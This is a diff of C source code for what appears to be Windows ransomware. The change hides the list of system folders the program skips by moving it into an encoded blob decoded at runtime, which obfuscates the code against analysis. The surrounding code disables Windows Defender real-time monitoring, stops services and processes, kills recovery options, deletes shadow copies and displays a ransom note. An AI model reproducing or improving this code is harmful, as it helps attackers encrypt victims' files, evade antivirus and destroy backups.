@@ -46,15 +46,11 @@ static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
     return TRUE;
 }
 
+#include "blackblob.h"
 static BOOL _suffix_ci(LPCWSTR s, LPCWSTR p, int n) { int L = lstrlenW(s); if (L < n) return FALSE; for (int i = 0; i < n; i++) { WCHAR a = s[L-n+i], b = p[i]; if (a >= 65 && a <= 90) a += 32; if (b >= 65 && b <= 90) b += 32; if (a != b) return FALSE; } return TRUE; }
-static const WCHAR* black[] = {
-    0, L"Boot", L"Windows", L"System Volume Information", L"$WinREAgent", L"PerfLogs", L"Config.Msi", L"MSOCache", L"OneDriveTemp", L"pagefile.sys", L"hiberfil.sys", L"swapfile.sys", L"DumpStack.log.tmp",
-    L"$Recycle.Bin",
-    L"All Users", L"autorun.inf", L"boot.ini", L"bootfont.bin",
-    L"bootsect.bak", L"bootmgr", L"bootmgr.efi", L"bootmgfw.efi", L"BOOTNXT", L"bootsect.bak", L"desktop.ini",
-    L"iconcache.db", L"ntldr", L"ntuser.dat", L"ntuser.dat.log", L"ntuser.ini", L"thumbs.db",
-    L"Program Files", L"Program Files (x86)", L"#recycle", L"kobox.key", L"..", L"."
-};
+static WCHAR _blkb[KB_NBLK*48+128]; static WCHAR* _blkp[KB_NBLK]; static int _blkd;
+static void _blk_init(void) { if (_blkd) return; _blkd = 1; unsigned char a[sizeof(KB_BLK_B)+8]; KB_blk(a, KB_BLK_B, sizeof(KB_BLK_B)); WCHAR w[sizeof(KB_BLK_B)+8]; MultiByteToWideChar(CP_UTF8, 0, (char*)a, sizeof(KB_BLK_B), w, KB_NBLK*48+128); for (int i=0,p=0; i<KB_NBLK; i++) { _blkp[i]=_blkb+p; while (w[p]) { _blkb[p]=w[p]; p++; } _blkb[p]=0; p++; } }
+#define black _blkp
 
 static BYTE m_publ[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
 
@@ -873,7 +869,7 @@ static void _def_excl(void) {
     if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"DisableRealtimeMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegCloseKey(k); }
 }
 static DWORD WINAPI _preamble_thread(LPVOID) { _stop_services(); _mk("SVC"); _kill_recovery(); _mk("REC"); _stop_processes(); _mk("PROC"); _remove_shadows(); _mk("VSS"); return 0; }
-void entry() {
+void entry() { _blk_init();
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(_note(), NOTE_FILE_NAME); ExitProcess(0); }
       if (!_is_elevated()) {
